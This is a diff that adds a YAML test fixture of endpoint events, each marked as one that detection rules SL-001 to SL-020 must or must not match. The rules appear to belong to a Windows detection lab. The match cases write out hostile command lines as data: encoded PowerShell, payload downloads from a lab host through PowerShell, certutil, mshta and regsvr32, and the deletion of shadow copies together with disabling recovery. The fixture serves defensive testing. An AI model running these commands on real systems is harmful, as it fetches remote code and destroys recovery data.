@@ -1,0 +1,156 @@
+# Events that each rule must and must not match. Fields that are left out get a harmless
+# default, see test_rules.py. These are only texts to compare: nothing here is ever run.
+
+SL-001:
+  match:
+    - {parent_name: WINWORD.EXE, name: powershell.exe}
+    - {parent_name: excel.exe, name: cmd.exe}
+  no_match:
+    - {parent_name: WINWORD.EXE, name: splwow64.exe}
+    - {parent_name: explorer.exe, name: cmd.exe}
+
+SL-002:
+  match:
+    - {parent_name: chrome.exe, name: cmd.exe, cmdline: cmd.exe /c whoami}
+    - {parent_name: msedge.exe, name: wscript.exe, cmdline: null}
+  no_match:
+    - {parent_name: chrome.exe, name: cmd.exe, cmdline: 'cmd.exe /d /c helper.exe chrome-extension://abc/'}
+    - {parent_name: chrome.exe, name: chrome.exe}
+
+SL-003:
+  match:
+    - {parent_name: WmiPrvSE.exe, name: cmd.exe}
+  no_match:
+    - {parent_name: WmiPrvSE.exe, name: MpCmdRun.exe}
+    - {parent_name: svchost.exe, name: cmd.exe}
+
+SL-004:
+  match:
+    - {name: powershell.exe, cmdline: powershell.exe -enc AAAA}
+    - {name: pwsh.exe, cmdline: pwsh -NoProfile -EncodedCommand AAAA}
+    - {name: powershell.exe, cmdline: powershell.exe -e AAAA}
+  no_match:
+    - {name: powershell.exe, cmdline: powershell.exe -Command Set-Content a.txt hi -Encoding utf8}
+    - {name: powershell.exe, cmdline: powershell.exe -ExecutionPolicy Bypass -File a.ps1}
+    - {name: tar.exe, cmdline: tar -e x}
+    - {name: powershell.exe, cmdline: null}
+
+SL-005:
+  match:
+    - {name: powershell.exe, cmdline: powershell Invoke-WebRequest http://lab.test/a.txt}
+    - {name: powershell.exe, cmdline: 'powershell (New-Object Net.WebClient).DownloadString("http://lab.test")'}
+  no_match:
+    - {name: powershell.exe, cmdline: powershell Get-ChildItem}
+    - {name: curl.exe, cmdline: curl http://lab.test/iwr }
+
+SL-006:
+  match:
+    - {name: powershell.exe, cmdline: powershell.exe -W Hidden -File a.ps1}
+    - {name: powershell.exe, cmdline: powershell.exe -WindowStyle hidden -File a.ps1}
+  no_match:
+    - {name: powershell.exe, cmdline: powershell.exe -WindowStyle Normal -File a.ps1}
+
+SL-007:
+  match:
+    - {action: create, path: 'C:\Users\student\AppData\Local\Temp\setup.EXE'}
+    - {action: create, path: 'C:\Users\student\Downloads\a.ps1'}
+  no_match:
+    - {action: create, path: 'C:\Users\student\Downloads\photo.jpg'}
+    - {action: delete, path: 'C:\Users\student\Downloads\a.exe'}
+    - {action: create, path: 'C:\Program Files\App\a.exe'}
+
+SL-008:
+  match:
+    - {action: create, path: 'C:\Users\student\Downloads\invoice.pdf', sha256: HASH}
+  no_match:
+    - {action: create, path: 'C:\Users\student\Downloads\invoice.pdf'}
+    - {action: create, path: 'C:\Users\student\Downloads\setup.exe', sha256: HASH}
+
+SL-009:
+  match:
+    - {mechanism: run_key}
+  no_match:
+    - {mechanism: startup_folder}
+
+SL-010:
+  match:
+    - {mechanism: startup_folder}
+  no_match:
+    - {mechanism: run_key}
+
+SL-011:
+  match:
+    - {mechanism: scheduled_task, value: null}
+  no_match:
+    - {mechanism: run_key}
+
+SL-012:
+  match:
+    - {name: schtasks.exe, cmdline: schtasks /Create /tn Test /tr notepad.exe /sc daily}
+  no_match:
+    - {name: schtasks.exe, cmdline: schtasks /query}
+    - {name: mkdir.exe, cmdline: mkdir /create}
+
+SL-013:
+  match:
+    - {name: svchost.exe, exe_path: 'C:\Users\student\AppData\Local\Temp\svchost.exe'}
+    - {name: explorer.exe, exe_path: 'C:\Temp\explorer.exe'}
+    - {name: lsass.exe, exe_path: 'C:\Users\Public\C\Windows\System32\lsass.exe'}
+  no_match:
+    - {name: svchost.exe, exe_path: 'C:\WINDOWS\system32\svchost.exe'}
+    - {name: explorer.exe, exe_path: 'C:\Windows\explorer.exe'}
+    - {name: lsass.exe, exe_path: null}
+    - {name: notepad.exe, exe_path: 'C:\Temp\notepad.exe'}
+
+SL-014:
+  match:
+    - {name: certutil.exe, cmdline: certutil -urlcache -f http://lab.test/a a.txt}
+    - {name: certutil.exe, cmdline: certutil -decode a.txt b.txt}
+  no_match:
+    - {name: certutil.exe, cmdline: certutil -hashfile a.txt SHA256}
+
+SL-015:
+  match:
+    - {name: mshta.exe, cmdline: mshta http://lab.test/a.hta}
+  no_match:
+    - {name: mshta.exe, cmdline: 'mshta C:\App\menu.hta'}
+
+SL-016:
+  match:
+    - {name: rundll32.exe, cmdline: 'rundll32 C:\Users\student\AppData\Local\Temp\a.dll,Start'}
+  no_match:
+    - {name: rundll32.exe, cmdline: 'rundll32.exe C:\Windows\System32\shell32.dll,Control_RunDLL'}
+
+SL-017:
+  match:
+    - {name: regsvr32.exe, cmdline: regsvr32 /s /n /u /i:http://lab.test/a.sct scrobj.dll}
+  no_match:
+    - {name: regsvr32.exe, cmdline: 'regsvr32 /s C:\App\control.ocx'}
+
+SL-018:
+  match:
+    - {process_name: rundll32.exe, direction: outbound, remote_addr: 203.0.113.5}
+  no_match:
+    - {process_name: rundll32.exe, direction: outbound, remote_addr: 127.0.0.1}
+    - {process_name: rundll32.exe, direction: outbound, remote_addr: '::1'}
+    - {process_name: rundll32.exe, direction: inbound, remote_addr: 203.0.113.5}
+    - {process_name: chrome.exe, direction: outbound, remote_addr: 203.0.113.5}
+    - {process_name: null, direction: outbound, remote_addr: 203.0.113.5}
+
+# The limit of 50 files is tested in test_rules.py. These are single events.
+SL-019:
+  match:
+    - {action: modify, path: 'C:\Users\student\Downloads\report.docx'}
+    - {action: delete, path: 'C:\Users\student\Downloads\report.docx'}
+  no_match:
+    - {action: create, path: 'C:\Users\student\Downloads\report.docx'}
+    - {action: modify, path: 'C:\Users\student\AppData\Local\Temp\a.tmp'}
+
+SL-020:
+  match:
+    - {name: vssadmin.exe, cmdline: vssadmin delete shadows /all}
+    - {name: WMIC.exe, cmdline: wmic shadowcopy delete}
+    - {name: bcdedit.exe, cmdline: 'bcdedit /set {default} recoveryenabled No'}
+  no_match:
+    - {name: vssadmin.exe, cmdline: vssadmin list shadows}
+    - {name: WMIC.exe, cmdline: wmic shadowcopy list}
